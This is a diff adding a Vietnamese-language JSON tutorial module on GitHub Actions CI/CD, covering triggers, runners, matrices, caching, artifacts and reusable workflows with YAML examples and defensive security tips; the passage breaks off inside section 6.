@@ -1,0 +1,1769 @@
+{
+  "id": "github-actions",
+  "title": "GitHub Actions CI/CD",
+  "shortTitle": "GitHub Actions",
+  "icon": "🚀",
+  "category": "CI/CD",
+  "description": "Tự động hóa Build, Test, Security Scan và Deploy ngay trên GitHub với Workflows, Jobs, Matrix, Runners, Caching, Artifacts, OIDC và Reusable Workflows.",
+  "theory": [
+    {
+      "id": "core-concepts",
+      "title": "1. Kiến trúc cốt lõi & Cấu trúc YAML của GitHub Actions",
+      "summary": "Nắm vững mô hình Event → Workflow → Jobs → Steps → Runners, cách tổ chức file YAML trong .github/workflows/, điều phối luồng chạy song song/tuần tự với needs: và các trigger nền tảng.",
+      "content": [
+        "GitHub Actions là nền tảng tự động hóa CI/CD tích hợp trực tiếp vào GitHub repository. Mọi pipeline được định nghĩa bằng các file YAML đặt trong thư mục `.github/workflows/`. Khi một **Event** xảy ra (như `push`, `pull_request`, `release`, `schedule` theo lịch cron UTC, hoặc kích hoạt thủ công bằng `workflow_dispatch`), GitHub sẽ khởi chạy một **Workflow Run** tương ứng.",
+        "Bên trong một Workflow gồm một hoặc nhiều **Jobs**. Mặc định, tất cả các jobs trong cùng một workflow chạy **song song (parallel)** trên các máy ảo (**Runners**) hoàn toàn độc lập với nhau — chúng không chia sẻ chung filesystem hay biến môi trường. Để xây dựng đồ thị phụ thuộc (DAG) tuần tự — ví dụ chỉ chạy `build` sau khi `lint` và `test` đều thành công — ta khai báo từ khóa `needs: [lint, test]`. Ngược lại, các **Steps** bên trong cùng một job chạy **tuần tự (sequential)** trên cùng một runner instance và chia sẻ chung thư mục làm việc (`$GITHUB_WORKSPACE`).",
+        "Mỗi step có thể thực thi một hành động đóng gói sẵn thông qua `uses:` (ví dụ `actions/checkout@v4`) hoặc chạy lệnh shell trực tiếp qua `run:`. Ngoài ra, bạn có thể định cấu hình `defaults.run` (shell và working-directory mặc định), đặt `timeout-minutes` để tránh job treo ngốn hết quota (mặc định tối đa là 360 phút = 6 giờ), và chèn `[skip ci]` trong commit message khi muốn bỏ qua CI cho một commit `push` tài liệu thuần túy."
+      ],
+      "keyPoints": [
+        "Tất cả workflow YAML phải nằm trực tiếp trong thư mục `.github/workflows/` (hỗ trợ đuôi `.yml` hoặc `.yaml`, không hỗ trợ thư mục con).",
+        "**Jobs chạy song song mặc định** trên các ephemeral runner độc lập; dùng `needs:` để tạo thứ tự phụ thuộc dạng DAG.",
+        "**Steps trong cùng một job chạy tuần tự** và chia sẻ chung filesystem (`$GITHUB_WORKSPACE`), rất thuận tiện để `checkout` → `install` → `test` → `build`.",
+        "Trigger `schedule` luôn chạy theo **múi giờ UTC**, chỉ đọc workflow từ **default branch**, và có thể tự động bị vô hiệu hóa trên public repo sau 60 ngày không có commit.",
+        "Trigger `workflow_dispatch` cho phép chạy thủ công từ GitHub UI/CLI/API và hỗ trợ khai báo `inputs` kiểu `string`, `boolean`, `choice`, `environment`."
+      ],
+      "code": {
+        "lang": "yaml",
+        "title": ".github/workflows/ci.yml — Pipeline CI tiêu chuẩn với DAG Jobs",
+        "snippet": "name: Production CI Pipeline\n\non:\n  push:\n    branches: [main]\n  pull_request:\n    branches: [main]\n  workflow_dispatch:\n    inputs:\n      run_e2e:\n        description: 'Run E2E test suite'\n        type: boolean\n        default: false\n  schedule:\n    - cron: '0 2 * * 1-5' # 02:00 UTC từ Thứ 2 đến Thứ 6\n\ndefaults:\n  run:\n    shell: bash\n\njobs:\n  lint:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 10\n    steps:\n      - uses: actions/checkout@v4\n      - uses: actions/setup-node@v4\n        with:\n          node-version: 20\n          cache: npm\n      - run: npm ci\n      - run: npm run lint\n\n  unit-test:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - uses: actions/checkout@v4\n      - uses: actions/setup-node@v4\n        with:\n          node-version: 20\n          cache: npm\n      - run: npm ci\n      - run: npm test -- --coverage\n\n  build:\n    needs: [lint, unit-test]\n    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - uses: actions/checkout@v4\n      - run: npm ci && npm run build"
+      },
+      "callout": {
+        "type": "info",
+        "title": "Lưu ý về vòng đời Runner và Filesystem",
+        "text": "Mỗi job được cấp một VM mới hoàn toàn sạch. File bạn tạo ở job `unit-test` sẽ biến mất và không tồn tại ở job `build`. Để truyền file build hoặc kết quả test sang job sau, hãy dùng `actions/upload-artifact` hoặc xuất chuỗi ngắn qua `job outputs`."
+      }
+    },
+    {
+      "id": "triggers-and-filters",
+      "title": "2. Triggers, Filters & Concurrency Control",
+      "summary": "Tinh chỉnh chính xác thời điểm chạy workflow trong monorepo bằng branches, paths, types, hiểu rõ ranh giới bảo mật giữa pull_request và pull_request_target, và tối ưu tài nguyên với concurrency.",
+      "content": [
+        "Một hệ thống CI hiệu quả chỉ nên chạy những workflow thực sự cần thiết. GitHub Actions cung cấp các bộ lọc như `branches`/`branches-ignore`, `tags`/`tags-ignore`, `paths`/`paths-ignore` và activity `types`. Lưu ý rằng các cặp có `-ignore` là **loại trừ lẫn nhau (mutually exclusive)** — bạn không thể dùng cả `paths` và `paths-ignore` trong cùng một event. Khi kết hợp cả `branches` và `paths` trên cùng event `push`, quan hệ logic giữa chúng là **AND**: cả nhánh và đường dẫn file thay đổi đều phải khớp.",
+        "Mặc định, `on: pull_request` chỉ lắng nghe 3 activity types là `opened`, `synchronize` (có commit mới push lên PR) và `reopened`. Một bẫy vận hành kinh điển khi dùng `paths:` trên PR là nếu nhánh `main` cấu hình Branch Protection yêu cầu job đó là **Required Status Check**, nhưng PR không sửa file khớp `paths:`, workflow sẽ bị bỏ qua hoàn toàn và PR bị kẹt mãi ở trạng thái `Expected — Waiting for status to be reported`. Cách xử lý chuẩn là dùng một workflow/job điều phối (như `dorny/paths-filter`) để luôn báo cáo trạng thái thành công.",
+        "Về điều phối tài nguyên, khối `concurrency` nhóm các lần chạy theo một khóa duy nhất (ví dụ `${{ github.workflow }}-${{ github.ref }}`). Với PR CI, bật `cancel-in-progress: true` sẽ tự động hủy bản build cũ ngay khi developer push commit mới, giúp tiết kiệm hàng nghìn phút runner. Tuy nhiên, đối với workflow deploy (Terraform, Helm, DB migration), **tuyệt đối đặt `cancel-in-progress: false`** để các lượt deploy xếp hàng tuần tự thay vì bị ngắt giữa chừng gây hỏng state."
+      ],
+      "keyPoints": [
+        "Cặp bộ lọc `branches`/`branches-ignore`, `tags`/`tags-ignore`, `paths`/`paths-ignore` **không thể khai báo đồng thời** trong cùng một sự kiện.",
+        "Sự kiện `pull_request` từ fork chạy trong ngữ cảnh an toàn: `GITHUB_TOKEN` chỉ có quyền **read-only** và **không truy cập được repository secrets**.",
+        "Sự kiện `pull_request_target` chạy trong ngữ cảnh của **base branch** với quyền ghi và đầy đủ secrets — cực kỳ nguy hiểm nếu kết hợp checkout mã nguồn từ fork PR (lỗ hổng **Pwn Request**).",
+        "Mỗi `concurrency` group cho phép tối đa **1 run đang chạy (in-progress)** và **1 run đang chờ (pending)**; nếu xuất hiện run thứ 3, run pending cũ sẽ bị thay thế.",
+        "Bật `cancel-in-progress: true` cho CI trên Pull Request để giảm chi phí, nhưng luôn đặt `cancel-in-progress: false` cho Production Deployment."
+      ],
+      "table": {
+        "headers": [
+          "Tiêu chí",
+          "pull_request",
+          "pull_request_target"
+        ],
+        "rows": [
+          [
+            "Ngữ cảnh YAML & Commit",
+            "Merge commit giả lập của PR (`refs/pull/<n>/merge`)",
+            "Base branch của repo đích (ví dụ `main`)"
+          ],
+          [
+            "Quyền `GITHUB_TOKEN` (Fork PR)",
+            "Read-only",
+            "Read/Write (theo cấu hình mặc định/permissions)"
+          ],
+          [
+            "Truy cập Repository Secrets (Fork PR)",
+            "Không (trừ `GITHUB_TOKEN` read-only)",
+            "Có đầy đủ secrets"
+          ],
+          [
+            "Rủi ro bảo mật",
+            "Thấp (an toàn cho build/test code từ fork)",
+            "Rất cao nếu checkout & chạy code từ PR head"
+          ],
+          [
+            "Trường hợp sử dụng đúng",
+            "Build, unit test, lint mọi PR kể cả từ cộng đồng",
+            "Gán label, comment chào mừng PR mà KHÔNG chạy code untrusted"
+          ]
+        ]
+      },
+      "code": {
+        "lang": "yaml",
+        "title": ".github/workflows/api-ci.yml — Path Filters & Concurrency Group",
+        "snippet": "name: Backend API CI\n\non:\n  push:\n    branches: [main]\n    paths:\n      - 'services/api/**'\n      - 'packages/shared/**'\n      - '.github/workflows/api-ci.yml'\n  pull_request:\n    types: [opened, synchronize, reopened]\n    branches: [main]\n    paths:\n      - 'services/api/**'\n      - 'packages/shared/**'\n\nconcurrency:\n  group: ${{ github.workflow }}-${{ github.event.pull_request.number || github.ref }}\n  cancel-in-progress: ${{ github.event_name == 'pull_request' }}\n\njobs:\n  test-api:\n    runs-on: ubuntu-24.04\n    defaults:\n      run:\n        working-directory: services/api\n    steps:\n      - uses: actions/checkout@v4\n      - run: go test -race ./..."
+      },
+      "callout": {
+        "type": "warning",
+        "title": "Cảnh báo lỗ hổng Pwn Request với pull_request_target",
+        "text": "Không bao giờ kết hợp `on: pull_request_target` với `actions/checkout` trỏ tới `ref: ${{ github.event.pull_request.head.sha }}` rồi chạy `npm install`, `make`, hoặc script bất kỳ. Kẻ tấn công chỉ cần sửa `package.json` trong fork PR để đánh cắp toàn bộ secrets và `GITHUB_TOKEN` có quyền ghi của bạn."
+      }
+    },
+    {
+      "id": "runners-and-execution",
+      "title": "3. Runners, Container Jobs & Service Containers",
+      "summary": "Lựa chọn giữa GitHub-hosted và Self-hosted Runners (ARC trên Kubernetes), chạy integration test bằng Service Containers (PostgreSQL/Redis) và giao tiếp giữa các step qua Environment Files.",
+      "content": [
+        "**Runner** là máy chủ thực thi các job trong workflow. GitHub cung cấp **GitHub-hosted Runners** (`ubuntu-24.04`, `macos-15`, `windows-2022`, và Larger Runners nhiều CPU/GPU hơn) được khởi tạo mới cho từng job và hủy ngay sau khi hoàn tất. Trong thực tế production, nên ghim phiên bản OS cụ thể như `ubuntu-24.04` thay vì `ubuntu-latest` để tránh breaking changes bất ngờ khi GitHub nâng cấp image mặc định.",
+        "Khi cần truy cập tài nguyên trong Private VPC/On-premise, dùng phần cứng chuyên biệt, hoặc giảm chi phí ở quy mô lớn, các đội DevOps triển khai **Self-hosted Runners**. Thực hành tốt nhất hiện nay là sử dụng **Actions Runner Controller (ARC)** trên Kubernetes để tự động scale các **ephemeral runner Pods** (mỗi Pod chạy đúng 1 job rồi hủy), thay vì duy trì VM persistent dễ tồn đọng rác và tiềm ẩn rủi ro rò rỉ dữ liệu giữa các job. Tuyệt đối không gắn persistent self-hosted runner vào public repository.",
+        "Để chạy Integration Tests mà không phải cài đặt database thủ công, GitHub Actions hỗ trợ **Service Containers** (`services:`) chạy sidecar song song với job (ví dụ PostgreSQL, Redis, Elasticsearch) kèm `--health-cmd` đảm bảo service sẵn sàng trước khi test chạy. Bên trong các step, để truyền dữ liệu sang step sau theo chuẩn hiện đại (thay thế lệnh cũ đã bị khai tử `::set-output` và `::set-env`), ta ghi trực tiếp vào các Environment Files: `$GITHUB_OUTPUT`, `$GITHUB_ENV`, `$GITHUB_PATH` và `$GITHUB_STEP_SUMMARY`."
+      ],
+      "keyPoints": [
+        "Ghi `key=value` vào **`$GITHUB_OUTPUT`** để xuất output của step (truy cập bằng `${{ steps.<id>.outputs.key }}`).",
+        "Ghi `VAR=value` vào **`$GITHUB_ENV`** để thiết lập biến môi trường cho toàn bộ các step tiếp theo trong cùng job.",
+        "Ghi đường dẫn thư mục vào **`$GITHUB_PATH`** để bổ sung binary mới cài vào biến `PATH` hệ thống.",
+        "Ghi nội dung Markdown vào **`$GITHUB_STEP_SUMMARY`** để hiển thị bảng báo cáo đẹp mắt (coverage, terraform plan) ngay trên Job Summary UI.",
+        "Khi job chạy trực tiếp trên host runner (`ubuntu-24.04`) kết hợp `services:`, ứng dụng kết nối tới service qua `localhost:<mapped-port>`; còn khi job chạy trong `container:`, các container nằm cùng Docker network nên kết nối trực tiếp bằng **tên service** (ví dụ `postgres:5432`)."
+      ],
+      "table": {
+        "headers": [
+          "Tiêu chí",
+          "GitHub-hosted Runners",
+          "Self-hosted Runners (ARC / VM)"
+        ],
+        "rows": [
+          [
+            "Vận hành & Bảo trì",
+            "GitHub quản lý hoàn toàn OS, vá lỗi tự động",
+            "Đội ngũ DevOps tự quản lý, cập nhật và bảo mật"
+          ],
+          [
+            "Tính cô lập (Isolation)",
+            "100% Ephemeral VM mới cho từng job",
+            "Cần thiết lập Ephemeral (khuyến nghị ARC trên K8s)"
+          ],
+          [
+            "Truy cập Private VPC / On-prem",
+            "Không trực tiếp (trừ cấu hình Private Networking trả phí)",
+            "Truy cập trực tiếp nội mạng VPC / private registry"
+          ],
+          [
+            "Tùy biến CPU / RAM / GPU",
+            "Theo các gói cấu hình sẵn của GitHub",
+            "Tùy biến hoàn toàn theo hạ tầng Cloud / Bare-metal"
+          ],
+          [
+            "An toàn cho Public Repo",
+            "An toàn mặc định",
+            "Cực kỳ rủi ro nếu không cô lập mạng & ephemeral VM"
+          ]
+        ]
+      },
+      "code": {
+        "lang": "yaml",
+        "title": "Integration Tests với Service Containers & Environment Files",
+        "snippet": "jobs:\n  integration-test:\n    runs-on: ubuntu-24.04\n    services:\n      postgres:\n        image: postgres:16-alpine\n        env:\n          POSTGRES_USER: app\n          POSTGRES_PASSWORD: secret\n          POSTGRES_DB: app_test\n        ports:\n          - 5432:5432\n        options: >-\n          --health-cmd pg_isready\n          --health-interval 10s\n          --health-timeout 5s\n          --health-retries 5\n      redis:\n        image: redis:7-alpine\n        ports:\n          - 6379:6379\n        options: >-\n          --health-cmd \"redis-cli ping\"\n          --health-interval 10s\n          --health-timeout 5s\n          --health-retries 5\n\n    steps:\n      - uses: actions/checkout@v4\n\n      - name: Prepare environment & outputs\n        id: meta\n        run: |\n          echo \"DATABASE_URL=postgres://app:secret@localhost:5432/app_test\" >> \"$GITHUB_ENV\"\n          echo \"REDIS_URL=redis://localhost:6379\" >> \"$GITHUB_ENV\"\n          echo \"short_sha=${GITHUB_SHA::7}\" >> \"$GITHUB_OUTPUT\"\n          echo \"$HOME/.local/bin\" >> \"$GITHUB_PATH\"\n\n      - name: Run integration suite\n        run: pytest tests/integration --junitxml=report.xml\n\n      - name: Publish Step Summary\n        if: always()\n        run: |\n          echo \"### Integration Test (${{ steps.meta.outputs.short_sha }})\" >> \"$GITHUB_STEP_SUMMARY\"\n          echo \"- Database: PostgreSQL 16 + Redis 7\" >> \"$GITHUB_STEP_SUMMARY\" "
+      },
+      "callout": {
+        "type": "warning",
+        "title": "Tránh lỗi multi-line khi ghi vào $GITHUB_OUTPUT và $GITHUB_ENV",
+        "text": "Nếu giá trị có nhiều dòng (như changelog hay JSON), phải dùng cú pháp heredoc delimiter: `{ echo 'body<<EOF'; echo \"$DATA\"; echo 'EOF'; } >> \"$GITHUB_OUTPUT\"` (hoặc sinh delimiter ngẫu nhiên bằng `openssl rand -hex 8` nếu dữ liệu không đáng tin cậy để tránh injection vào `GITHUB_ENV`)."
+      }
+    },
+    {
+      "id": "contexts-expressions-matrix",
+      "title": "4. Contexts, Expressions, Conditionals & Matrix Strategy",
+      "summary": "Làm chủ hệ thống ${{ ... }} contexts (github, secrets, vars, needs, steps), hàm kiểm tra trạng thái (success(), failure(), always()), và kiểm thử đa nền tảng với strategy.matrix.",
+      "content": [
+        "GitHub Actions cung cấp một ngôn ngữ biểu thức mạnh mẽ nằm trong cặp dấu `${{ ... }}` để đọc dữ liệu động từ các **Contexts** như `github` (thông tin sự kiện, nhánh `github.ref`, commit `github.sha`), `env`, `vars` (biến cấu hình không nhạy cảm hiển thị rõ trong log), `secrets` (biến mật được mã hóa và tự động che dấu `***`), `steps`, `needs`, `job`, `runner` và `matrix`.",
+        "Mọi điều kiện `if:` trong job hoặc step đều được GitHub **ngầm bọc thêm `success()`** nếu bạn không gọi tường minh hàm trạng thái nào khác. Ví dụ `if: github.ref == 'refs/heads/main'` thực tế có nghĩa là `success() && github.ref == 'refs/heads/main'`. Khi cần gửi cảnh báo Slack ngay cả khi job trước bị fail, bạn bắt buộc phải viết `if: failure()` hoặc `if: always() && ...`. Đặc biệt lưu ý: `always()` chạy kể cả khi người dùng bấm Cancel workflow; nếu không muốn chạy lúc bị hủy, hãy dùng `if: ${{ !cancelled() }}`.",
+        "Để kiểm thử trên nhiều phiên bản runtime, hệ điều hành hoặc kiến trúc CPU cùng lúc, `strategy.matrix` tự động tạo tích Descartes từ các danh sách giá trị và chạy song song. Bạn có thể tinh chỉnh tổ hợp bằng `include` (thêm tổ hợp hoặc bổ sung thuộc tính phụ) và `exclude` (loại bỏ tổ hợp không tương thích), tắt `fail-fast: false` nếu muốn xem toàn bộ kết quả matrix ngay cả khi một job lỗi, và giới hạn tải hệ thống bằng `max-parallel`. Với bài toán monorepo quy mô lớn, bạn còn có thể sinh **Dynamic Matrix** bằng cách xuất chuỗi JSON từ job 1 rồi nạp qua `fromJSON(needs.detect.outputs.matrix)` ở job 2."
+      ],
+      "keyPoints": [
+        "Phân tách rạch ròi giữa **`secrets`** (API key, mật khẩu — mã hóa và mask log) và **`vars`** (URL, tên cụm K8s, feature flag — plain-text dễ debug).",
+        "Mặc định `strategy.fail-fast` là **`true`**: hễ một job trong matrix thất bại, GitHub lập tức hủy mọi job matrix còn lại đang chạy.",
+        "Để Job B nhận dữ liệu từ Job A, Job A phải khai báo `outputs:` ở cấp job (ánh xạ từ `steps.<id>.outputs.*`) và Job B đọc qua `${{ needs.job-a.outputs.* }}`.",
+        "Nếu Job C có `needs: [job-a, job-b]` và một job bị **skipped**, Job C mặc định cũng bị **skipped** trừ khi dùng `if: always() && ...` kết hợp kiểm tra `needs.<job>.result`.",
+        "Hàm `fromJSON()` kết hợp với job outputs cho phép xây dựng **Dynamic Matrix** — chỉ build những microservice thực sự có thay đổi trong PR."
+      ],
+      "code": {
+        "lang": "yaml",
+        "title": "Dynamic Matrix, Include/Exclude & Conditional Notifications",
+        "snippet": "jobs:\n  detect-changes:\n    runs-on: ubuntu-24.04\n    outputs:\n      services: ${{ steps.filter.outputs.services }}\n    steps:\n      - id: filter\n        run: echo 'services=[\"auth\",\"billing\",\"orders\"]' >> \"$GITHUB_OUTPUT\"\n\n  test-matrix:\n    needs: detect-changes\n    runs-on: ${{ matrix.os }}\n    strategy:\n      fail-fast: false\n      max-parallel: 4\n      matrix:\n        os: [ubuntu-24.04, macos-15]\n        node: [20, 22]\n        exclude:\n          - os: macos-15\n            node: 20\n        include:\n          - os: ubuntu-24.04\n            node: 22\n            experimental: true\n    continue-on-error: ${{ matrix.experimental || false }}\n    steps:\n      - uses: actions/checkout@v4\n      - uses: actions/setup-node@v4\n        with:\n          node-version: ${{ matrix.node }}\n      - run: npm ci && npm test\n\n  build-services:\n    needs: [detect-changes, test-matrix]\n    runs-on: ubuntu-24.04\n    strategy:\n      matrix:\n        service: ${{ fromJSON(needs.detect-changes.outputs.services) }}\n    steps:\n      - run: echo \"Building service ${{ matrix.service }} for ${{ vars.DEPLOY_REGION }}\"\n\n  notify-on-failure:\n    needs: [test-matrix, build-services]\n    if: ${{ failure() && !cancelled() && github.ref == 'refs/heads/main' }}\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo \"Alerting on-call channel for failed main pipeline!\" "
+      },
+      "callout": {
+        "type": "tip",
+        "title": "Mẹo tránh bẫy continue-on-error trong Matrix thử nghiệm",
+        "text": "Khi kiểm thử trên phiên bản ngôn ngữ mới (như Node 23 nightly hoặc Go tip), hãy gắn thêm thuộc tính `experimental: true` trong `matrix.include` và đặt `continue-on-error: ${{ matrix.experimental || false }}` để cảnh báo lỗi mà không chặn merge PR."
+      }
+    },
+    {
+      "id": "caching-and-artifacts",
+      "title": "5. Caching Dependencies, Docker Layer Cache & Artifacts",
+      "summary": "Tăng tốc thời gian build gấp 3–10 lần với actions/cache@v4, Docker Buildx GHA/Registry cache, và chia sẻ build outputs giữa các job bằng actions/upload-artifact@v4.",
+      "content": [
+        "Vì mỗi job chạy trên một runner VM mới tinh, việc tải lại toàn bộ `node_modules`, Go modules, Python wheels hoặc build lại Docker layers từ đầu sẽ tốn rất nhiều thời gian và chi phí. **`actions/cache@v4`** giải quyết bài toán này bằng cách nén và lưu các thư mục dependency theo một `key` duy nhất (thường kết hợp hệ điều hành và `hashFiles('**/package-lock.json')`). Nếu exact `key` bị miss (ví dụ bạn vừa nâng cấp 1 thư viện), GitHub sẽ duyệt danh sách `restore-keys` theo cơ chế **prefix matching** từ trên xuống để khôi phục bản cache gần nhất, giúp package manager chỉ cần tải phần chênh lệch.",
+        "Cache trong GitHub Actions có tính **bất biến (immutable)**: một khi exact `key` đã tồn tại, nó sẽ không bị ghi đè lại. Mỗi repository có giới hạn tổng dung lượng cache mặc định là **10 GB** và cache không được truy cập quá **7 ngày** sẽ tự động bị xóa (LRU eviction). Về bảo mật, cache được **phân lập theo nhánh (branch scoping)**: một nhánh chỉ đọc được cache của chính nó, base branch và default branch — nhánh `feature-A` không thể đọc cache của `feature-B` để ngăn chặn cache poisoning.",
+        "Với Docker, `docker/build-push-action@v6` kết hợp Buildx cho phép cache từng layer (kể cả các stage trung gian với `mode=max`) trực tiếp lên GitHub Actions Cache (`type=gha`) hoặc Container Registry (`type=registry`). Trong khi đó, **`actions/upload-artifact@v4`** và **`download-artifact@v4`** được dùng để lưu trữ kết quả đầu ra của chính workflow run hiện tại (binary, test coverage, Playwright traces) nhằm truyền giữa các job hoặc tải về phân tích. Lưu ý quan trọng: kể từ v4, artifact cũng là **immutable** — nhiều matrix job không thể upload đè vào cùng một tên artifact mà phải đặt tên riêng rồi ghép bằng `merge-multiple: true` khi tải về."
+      ],
+      "keyPoints": [
+        "Các action chính thức như `actions/setup-node`, `setup-go`, `setup-python` đã tích hợp sẵn tham số `cache:` — ưu tiên dùng trước khi tự cấu hình `actions/cache` thủ công.",
+        "Mỗi repository có quota cache mặc định **10 GB** và tự động xóa sau **7 ngày** không sử dụng; hãy dùng `scope=` khi bật `type=gha` cho nhiều Docker image để tránh cache thrashing.",
+        "**Cache** dùng để tăng tốc tái sử dụng dependencies giữa nhiều workflow runs; **Artifact** dùng để lưu trữ & chia sẻ sản phẩm đầu ra của một workflow run cụ thể (retention mặc định **90 ngày**).",
+        "Trong `actions/upload-artifact@v4`, artifacts là **immutable** — đặt tên động như `test-results-${{ matrix.shard }}` và dùng `merge-multiple: true` ở bước `download-artifact@v4`.",
+        "Khi build Docker image lớn trong monorepo, `cache-to: type=registry,ref=ghcr.io/org/app:buildcache,mode=max` tránh chiếm hết giới hạn 10 GB cache của repo."
+      ],
+      "table": {
+        "headers": [
+          "Đặc điểm",
+          "Cache (actions/cache)",
+          "Artifacts (upload/download-artifact)"
+        ],
+        "rows": [
+          [
+            "Mục đích chính",
+            "Lưu dependencies / build cache để tăng tốc các run sau",
+            "Lưu kết quả build, binary, test report để truyền giữa jobs hoặc tải về"
+          ],
+          [
+            "Phạm vi chia sẻ",
+            "Giữa nhiều Workflow Runs (có phân lập nhánh)",
+            "Trong cùng một Workflow Run (và tải xuống qua UI/API)"
+          ],
+          [
+            "Thời gian lưu trữ",
+            "7 ngày không truy cập (hoặc bị đẩy khi đầy 10 GB)",
+            "Mặc định 90 ngày (tùy chỉnh `retention-days: 1..90`)"
+          ],
+          [
+            "Tải trực tiếp từ UI",
+            "Không (chỉ xem metadata & xóa)",
+            "Có (tải file `.zip` trực tiếp từ trang Summary)"
+          ],
+          [
+            "Tính bất biến (v4)",
+            "Immutable theo exact `key`",
+            "Immutable theo tên artifact trong cùng run"
+          ]
+        ]
+      },
+      "code": {
+        "lang": "yaml",
+        "title": "Caching Dependencies, Docker Buildx GHA Cache & Artifact v4",
+        "snippet": "jobs:\n  build-app:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@v4\n\n      - name: Cache Cargo dependencies\n        uses: actions/cache@v4\n        with:\n          path: |\n            ~/.cargo/bin/\n            ~/.cargo/registry/index/\n            ~/.cargo/registry/cache/\n            target/\n          key: ${{ runner.os }}-cargo-${{ hashFiles('**/Cargo.lock') }}\n          restore-keys: |\n            ${{ runner.os }}-cargo-\n\n      - run: cargo build --release\n\n      - name: Upload compiled binary\n        uses: actions/upload-artifact@v4\n        with:\n          name: app-binary-linux-amd64\n          path: target/release/my-api\n          retention-days: 7\n\n  build-docker:\n    needs: build-app\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@v4\n      - uses: actions/download-artifact@v4\n        with:\n          name: app-binary-linux-amd64\n          path: ./dist\n      - uses: docker/setup-buildx-action@v3\n      - uses: docker/build-push-action@v6\n        with:\n          context: .\n          push: false\n          tags: my-api:ci\n          cache-from: type=gha,scope=my-api\n          cache-to: type=gha,scope=my-api,mode=max"
+      },
+      "callout": {
+        "type": "info",
+        "title": "Breaking Change quan trọng khi nâng cấp lên actions/upload-artifact@v4",
+        "text": "Ở v3, nhiều matrix jobs có thể upload nối tiếp vào cùng một tên artifact `coverage`. Ở v4, hành vi này sẽ báo lỗi xung đột tên vì artifact được tạo ngay lập tức và bất biến (tốc độ nhanh hơn đến 90%). Hãy thêm hậu tố `${{ matrix.os }}-${{ matrix.shard }}` vào tên artifact khi upload và dùng `pattern: coverage-*` kèm `merge-multiple: true` khi download."
+      }
+    },
+    {
+      "id": "reusability-custom-actions",
+      "title": "6. Reusable Workflows & Custom Actions",
+      "summary": "Chuẩn hóa CI/CD cho hàng chục đến hàng trăm repository bằng Reusable Workflows (workflow_call), tự viết Composite/JS/Docker Actions và phòng chống tấn công chuỗi cung ứng bằng SHA pinning.",
+      "content": [
+        "Khi tổ chức phát triển lên hàng chục microservice, việc sao chép file YAML lặp lại ở từng repository trở thành cơn ác mộng bảo trì. GitHub Actions giải quyết bài toán DRY ở hai tầng kiến trúc: **Custom Actions** (tái sử dụng ở cấp độ **Step**) và **Reusable Workflows** (tái sử dụng ở cấp độ **Job / Toàn bộ Pipeline**).",
+        "Một **Reusable Workflow** là file workflow chuẩn khai báo trigger `on: workflow_call` kèm `inputs`, `secrets` và `outputs`. Workflow gọi (caller) kích hoạt nó ở cấp `jobs.<id>.uses: org/repo/.github/workflows/deploy.yml@<sha>` và có thể truyền toàn bộ secrets nội bộ nhanh gọn bằng `secrets: inherit`. Reusable Workflows có thể lồng nhau tối đa **4 cấp** (tối đa 50 reusable workflows trong một run), cho phép đội Platform Engineering xây dựng bộ \"Golden Pipelines\" thống nhất cho toàn công ty.",
+        "Ở cấp độ Step, bạn có 3 loại **Custom Actions** định nghĩa qua file `action.yml`: **Composite Actions** (gom nhiều step shell/uses lại với nhau, bắt buộc ghi rõ `shell:` cho từng lệnh `run:`), **JavaScript/Node.js Actions** (chạy trực tiếp bằng Node runtime, khởi chạy cực nhanh và đa nền tảng Linux/macOS/Windows), và **Docker Container Actions** (đóng gói đầy đủ môi trường & tool bên trong image, nhưng **chỉ chạy được trên Linux runner** và tốn thời gian pull/build image). Với mọi third-party action hoặc reusable workflow bên ngoài tổ chức, hãy **ghim bằng full 40-character commit SHA** thay vì tag `@v4` vì Git tag có thể bị ghi đè nếu kho mã nguồn bị xâm nhập."
+      ],
+      "keyPoints": [
+        "**Reusable Workflows** dùng trigger `on: workflow_call`, được gọi ở cấp `job` (`jobs.<id>.uses:`) và hỗ trợ quản lý riêng `runs-on`, `environments`, `permissions` và `secrets`.",
+        "**Composite Actions** (`using: composite`) đóng gói nhiều step lặp lại (như cài toolchain, login registry) chạy ngay trên runner của caller; mọi `run:` bên trong **bắt buộc** khai báo `shell:`.",
+        "**JavaScript Actions** (`using: node20`) là lựa chọn tối ưu cho logic phức tạp cần chạy nhanh và hỗ trợ cả Linux, macOS, Windows.",
+        "**Docker Container Actions** (`using: docker`) phù hợp khi cần công cụ hệ thống đặc thù (Python, Go, Rust CLI), nhưng **chỉ hỗ trợ Linux runners**.",
+        "**SHA Pinning** (`uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2`) là tuyến phòng thủ bắt buộc chống lại tấn công tag hijacking (như sự cố `tj-actions/changed-files`)."
+      ],
+      "table": {
+        "headers": [
+          "Loại tái sử dụng",
+          "Cấp độ gọi",
+          "Hệ điều hành hỗ trợ",
+          "Tốc độ khởi chạy",
+          "Trường hợp dùng tốt nhất"
+        ],
+        "rows": [
+          [
+            "Composite Action",
+            "Step (`steps[].uses`)",
+            "Linux, macOS, Windows",
+            "Rất nhanh",
+            "Gom cụm lệnh setup/build/lint lặp lại giữa các jobs"
+          ],
+          [
+            "JavaScript Action",
+            "Step (`steps[].uses`)",
+            "Linux, macOS, Windows",
+            "Rất nhanh",
+            "Tương tác GitHub API, logic phức tạp, đa nền tảng"
+          ],
+          [
+            "Docker Container Action",
+            "Step (`steps[].uses`)",
+            "Chỉ Linux",
+            "Chậm hơn (pull/build)",
+            "Đóng gói CLI/runtime cố định (Terraform, Trivy, Python)"
+          ],
+          [
+            "Reusable Workflow",
+            "Job (`jobs.<id>.uses`)",
+            "Theo từng job bên trong",
+            "Bằng job thông thường",
+            "Chuẩn hóa toàn bộ pipeline CI/CD & deploy cho cả công ty"
+          ]
+        ]
+      },
+      "code": {
+        "lang": "yaml",
+        "title": "Reusable Workflow (Callee) & Caller Workflow với SHA Pinning",
